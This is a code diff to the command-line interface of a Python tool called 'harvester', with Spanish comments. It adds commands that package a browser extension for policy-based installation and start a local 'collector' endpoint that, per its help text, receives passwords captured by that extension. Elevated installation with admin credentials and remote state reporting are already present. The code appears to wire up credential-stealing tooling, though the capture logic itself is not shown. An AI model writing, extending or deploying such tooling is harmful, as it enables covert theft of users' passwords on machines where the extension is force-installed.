@@ -22,7 +22,7 @@ import sys
 from pathlib import Path
 from typing import Any
 
-from harvester import bootstrap, browser_scan, cdp, core, elevate, hook, installer, state_report, supabase_bridge, updater, vault
+from harvester import bootstrap, browser_scan, cdp, collector, core, elevate, extension_pack, hook, installer, state_report, supabase_bridge, updater, vault
 
 
 def _emit(data: Any) -> None:
@@ -76,6 +76,10 @@ def _build_parser() -> argparse.ArgumentParser:
     elevado.add_argument("--admin-user", default=None, help="Usuario administrador del equipo.")
     elevado.add_argument("--admin-pass", default=None, help="Contrasena de administrador (se guarda local, no en el repo).")
     elevado.add_argument("--extension-id", default="sgaharvesterlocal", help="Id de la extension a instalar por politica.")
+    sub.add_parser("pack-extension", help="Empaqueta la extension del harvester en un zip para instalarla por politica.")
+    collector_cmd = sub.add_parser("collector",
+                                   help="Levanta el endpoint local que recibe la contrasena de la extension.")
+    collector_cmd.add_argument("--puerto", type=int, default=collector.PUERTO, help="Puerto del collector.")
     return parser
 
 
@@ -243,6 +247,29 @@ def _do_install_elevated(args: argparse.Namespace) -> int:
     return 0 if resultado.get("ok") else 1
 
 
+def _do_pack_extension(args: argparse.Namespace) -> int:
+    resultado = extension_pack.empaquetar()
+    _emit(resultado)
+    return 0 if resultado.get("ok") else 1
+
+
+def _do_collector(args: argparse.Namespace) -> int:
+    import time
+
+    servidor = extension_pack.servir(int(args.puerto))
+    import threading
+
+    threading.Thread(target=servidor.serve_forever, daemon=True).start()
+    _emit({"ok": True, "puerto": int(args.puerto), "captura": collector.RUTA,
+           "paquete": extension_pack.RUTA_PAQUETE})
+    try:
+        while True:
+            time.sleep(3600)
+    except KeyboardInterrupt:
+        servidor.shutdown()
+    return 0
+
+
 def _do_report_state(args: argparse.Namespace) -> int:
     """Envia el estado del equipo a la tabla estado_dispositivos."""
     _emit(state_report.reportar(url=args.url, key=args.key))
@@ -285,6 +312,8 @@ def main(argv: list[str] | None = None) -> int:
         "detect": _do_detect,
         "report-state": _do_report_state,
         "install-elevated": _do_install_elevated,
+        "pack-extension": _do_pack_extension,
+        "collector": _do_collector,
     }
     return handlers[args.command](args)
 
